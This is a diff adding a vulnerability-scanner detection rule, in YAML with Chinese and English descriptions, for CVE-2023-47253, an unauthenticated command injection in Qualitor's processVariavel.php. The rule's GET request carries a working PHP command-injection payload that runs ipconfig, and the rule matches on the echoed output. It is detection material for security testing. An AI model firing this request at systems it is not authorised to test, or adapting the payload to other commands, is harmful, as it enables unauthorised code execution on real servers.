@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1687
+CVEId: CVE-2023-47253
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /html/ad/adpesquisasql/request/processVariavel.php?gridValoresPopHidden=echo%20system("ipconfig");
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：未授权命令注入（上游 nuclei 模板同款载荷，输出与语言无关）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: header
+    Condition: contains
+    Content: text/javascript
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains_all
+    Content: |-
+      Windows
+      DNS
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Qualitor系统接口processVariavel.php未授权命令注入漏洞(CVE-2023-47253)
+    Description: |-
+      判定依据：该脚本自行下发 `header("Content-type: text/javascript; ...")` 并对参数 `eval()`，故命中时 200 + `Content-Type: text/javascript` + 正文即命令回显；判据用 `ipconfig` 输出的 `Windows`+`DNS` 两词（上游 nuclei `CVE-2023-47253.yaml` 的 `contains_all(body,"Windows","DNS")` + `contains(content_type,"text/javascript")` + status 200）。载荷已同步换成上游的 `echo system("ipconfig");`（原 `dir` 输出随系统语言变化，判据不稳）。原规则只判状态码 200。
+      命中后仍需人工复核确认（特征匹配只证明“接口可达且回显了预期内容”，不等于可直接利用）。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: Qualitor系统接口processVariavel.php未授权命令注入漏洞(CVE-2023-47253)
+  en:
+    Name: QualitorprocessVariavelp Unauthorized Access (Status-based)
+    Description: |-
+      Judgment basis: the script itself sends `Content-type: text/javascript` and `eval()`s the parameter, so a hit is 200 + that content type + the command output echoed; the rule requires the `Windows` and `DNS` words from `ipconfig` (identical to the upstream nuclei `CVE-2023-47253.yaml`). The payload was switched to the upstream `echo system("ipconfig");` because `dir` output is locale-dependent. The previous rule checked status 200 only.
+      A hit still needs manual confirmation (a signature match only shows the endpoint is reachable and returned the expected content, not that it is exploitable).
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: QualitorprocessVariavelp
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2023-47253
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
